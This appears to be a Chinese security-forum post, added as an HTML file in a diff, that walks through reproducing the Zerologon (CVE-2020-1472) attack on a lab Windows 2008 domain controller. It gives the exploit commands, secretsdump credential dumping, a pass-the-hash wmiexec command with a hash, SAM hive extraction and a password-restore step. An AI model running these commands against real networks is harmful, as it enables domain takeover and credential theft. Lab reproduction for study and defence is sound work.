@@ -1,0 +1,176 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>CVE-2020-1472 复现</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>CVE-2020-1472 复现</h1>
+
+<div class="meta">
+
+作者：abc188174
+
+<br>
+
+发布时间：2020-09-15 23:07:09
+
+<br>
+
+浏览：15968
+
+&nbsp;&nbsp;
+
+评论：31
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">CVE-2020-1472 复现</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-09-15 23:07:09</span>
+<span class="meta_comments"><a href="articles-57858.html#comments">31</a></span>
+                        <span class="meta_author"><a href="members-profile-13350.html" title="abc188174" rel="author" class="article-meta-data"><i class="fa fa-user"></i>abc188174</a></span>
+                        <span class="meta_eyes">15968</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+攻击机：kali2020&nbsp; &nbsp;&nbsp; &nbsp;受害者：windows2008<br>
+<a href="https://github.com/SecuraBV/CVE-2020-1472" target="_blank">https://github.com/SecuraBV/CVE-2020-1472</a>&nbsp; &nbsp; poc<br>
+<a href="https://github.com/dirkjanm/CVE-2020-1472" target="_blank">https://github.com/dirkjanm/CVE-2020-1472</a>&nbsp; &nbsp;&nbsp;&nbsp;exp<br>
+<br>
+1、本地搭建一个域环境<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/200916002773cc2ebdead2ae1c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/200916002773cc2ebdead2ae1c.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/20091600272445a9c4e26e7338.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/20091600272445a9c4e26e7338.png" class="size-full visible animated" width="480px"></a></div><br>
+2、使用poc验证<br>
+既然提示安装东西，那就&nbsp; &nbsp;pip install -r requirements.txt&nbsp;&nbsp;,之后再执行&nbsp; &nbsp;&nbsp;&nbsp;python3 zerologon_tester.py &lt;主机名&gt; &lt;ip&gt;<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/200916002758a424cf3b1f6102.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/200916002758a424cf3b1f6102.png" class="size-full visible animated" width="480px"></a></div><br>
+3、使用exp攻击，但是这个时候很多人的脚本回报错，是因为缺少 impacket，<a href="https://github.com/SecureAuthCorp/impacket" target="_blank">https://github.com/SecureAuthCorp/impacket</a>&nbsp;&nbsp;，python3 setup.py install&nbsp;&nbsp;//安装impacket，然后执行exp<br>
+python3 cve-2020-1472-exploit.py owa 192.168.137.137<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/2009160027f7e5bec1c2b56939.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/2009160027f7e5bec1c2b56939.png" class="size-full visible animated" width="480px"></a></div><br>
+4、使用impacket的secretsdump.py导出域控制上的hash<br>
+python3 secretsdump.py god.org/owa\<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="ebcfabdad2d9c5daddd3c5dad8dcc5dad8dc">[email&nbsp;protected]</a> -no-pass<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/200916002747b872c4faa911c6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/200916002747b872c4faa911c6.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+5、利用获取到的管理员hash来远程操作域控服务器<br>
+python3 wmiexec.py -hashes aad3b435b51404eeaad3b435b51404ee:13cf6cfe1f2fc41cd286c7c8caec978b god.org/<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="b6dadfc3ddd7dfd0d3d8d18687f6878f849887808e9887858198878581">[email&nbsp;protected]</a><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/20091600270415af800a14dd55.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/20091600270415af800a14dd55.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/2009160027ea24a2351d2bc2e8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/2009160027ea24a2351d2bc2e8.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/20091600275c4c85e947887882.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/20091600275c4c85e947887882.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+6、获取管理员hash，远程连接导出sam数据库中的原来的计算机hash<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/20091600259c34e0441bf835e7.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/20091600259c34e0441bf835e7.png" class="size-full visible animated" width="480px"></a></div><br>
+python3 secretsdump.py -sam sam.save -system system.save -security security.save LOCAL<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/200916002575bb054249136c7a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/200916002575bb054249136c7a.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+7、恢复计算机的hash<br>
+下载脚本 <a href="https://github.com/risksense/zerologon" target="_blank">https://github.com/risksense/zerologon</a><br>
+python3 reinstall_original_pw.py owa 192.168.137.137 ad611ebf4fd2de9448a33ba693b212f4&nbsp; &nbsp;&nbsp;&nbsp;//注意hash的部分，只有后半部分<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/20091600253ee2168e56d0b5d4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/20091600253ee2168e56d0b5d4.png" class="size-full visible animated" width="480px"></a></div><br>
+8、恢复计算机的hash<br>
+使用impacket的脚本来登录域控来验证hash<br>
+使用7步骤的脚本回复hash前<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/2009160025e0affb8a3cb9dd57.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/2009160025e0affb8a3cb9dd57.png" class="size-full visible animated" width="480px"></a></div><br>
+使用7步骤脚本恢复hash后<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2009/2009160025a918b925950fd5de.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2009/2009160025a918b925950fd5de.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/33/50_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13350.html"><span>abc188174</span></a><span class="posts">41篇文章</span><span class="posts">351篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
